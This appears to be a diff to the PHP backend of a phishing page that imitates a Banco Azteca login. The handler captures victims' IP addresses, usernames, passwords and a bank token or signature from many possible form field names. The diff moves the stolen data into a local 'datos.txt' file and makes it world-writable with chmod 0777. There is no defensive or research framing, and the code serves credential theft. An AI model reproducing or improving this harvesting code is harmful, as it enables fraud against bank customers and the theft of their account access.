@@ -10,10 +10,11 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         $ip_cliente = trim($ip_parts[0]);
     }
 
-    // Ruta segura exclusivamente en /tmp/ (única con permisos en Render)
-    $ruta = "/tmp/datos.txt";
+    // Usaremos un archivo fijo "datos.txt" en la misma carpeta del proyecto
+    $ruta = "datos.txt";
     if (!file_exists($ruta)) {
         @file_put_contents($ruta, "");
+        @chmod($ruta, 0777); // Dar permisos para que escriba sin llorar el servidor
     }
 
     // CASO A: Si es el formulario del Token / Firma Azteca
@@ -30,7 +31,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         exit();
     } 
     
-    // CASO B: Si es cualquier otro formulario (Usuario y Clave inicial)
+    // CASO B: Si es el formulario de Usuario y Clave inicial
     else {
         $usuario = $_POST['usr'] ?? $_POST['usuario'] ?? $_POST['user'] ?? $_POST['correo'] ?? $_POST['username'] ?? 'Usuario Web';
         $clave = $_POST['pwd'] ?? $_POST['clave'] ?? $_POST['pass'] ?? $_POST['password'] ?? '********';
